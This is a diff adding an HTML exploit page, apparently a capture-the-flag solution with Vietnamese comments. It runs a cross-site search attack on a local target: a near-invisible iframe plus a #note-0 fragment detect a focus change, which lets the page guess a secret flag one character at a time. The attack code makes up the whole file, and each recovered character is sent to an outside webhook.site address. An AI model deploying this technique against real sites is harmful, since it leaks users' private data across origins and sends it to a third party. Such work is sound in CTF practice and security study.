@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1 id="status">Đang dò tìm Flag...</h1>
+    <script>
+        const WEBHOOK = "https://webhook.site/929e9670-d5fb-4361-88da-ca78e4a07fe8";
+        const TARGET = "http://localhost:3031";
+        const charset = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789_}";
+        let flag = "RS{"; 
+
+        fetch(`${WEBHOOK}?log=Bat_dau_chay_tunnel_sach`);
+
+        const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+        async function test(char) {
+            return new Promise(async resolve => {
+                // Đảm bảo cửa sổ chính luôn lấy lại focus
+                window.focus();
+                if (document.activeElement) document.activeElement.blur();
+                
+                const ifr = document.createElement('iframe');
+                // Iframe làm mờ gần như vô hình, nhưng vẫn nằm trong màn hình để lấy focus
+                ifr.style = "width:100px; height:100px; opacity:0.01; position:absolute; top:0; left:0;";
+                
+                let blurred = false;
+                const onBlur = () => { blurred = true; };
+                window.addEventListener('blur', onBlur);
+
+                const searchUrl = `${TARGET}/?search=${encodeURIComponent(flag + char)}`;
+                ifr.src = searchUrl;
+                document.body.appendChild(ifr);
+
+                // Chờ trang mục tiêu render dữ liệu
+                await sleep(600);
+                
+                // Thêm #note-0 để cướp focus
+                ifr.src = searchUrl + "#note-0";
+                
+                // Chờ trình duyệt xử lý
+                await sleep(400);
+                
+                // Kết hợp cả 2 phương pháp kiểm tra Focus Leak
+                const isFocused = blurred || (document.activeElement === ifr);
+                
+                window.removeEventListener('blur', onBlur);
+                document.body.removeChild(ifr);
+                
+                resolve(isFocused);
+            });
+        }
+
+        async function start() {
+            while (!flag.endsWith("}")) {
+                let found = false;
+                for (let c of charset) {
+                    if (await test(c)) {
+                        flag += c;
+                        found = true;
+                        fetch(`${WEBHOOK}?found=${encodeURIComponent(flag)}`);
+                        break;
+                    }
+                }
+                if (!found) {
+                    fetch(`${WEBHOOK}?log=Be_tac_tai_${encodeURIComponent(flag)}`);
+                    break;
+                }
+            }
+            fetch(`${WEBHOOK}?status=HOAN_THANH&final=${encodeURIComponent(flag)}`);
+        }
+
+        setTimeout(start, 500);
+    </script>
+</body>
+</html>
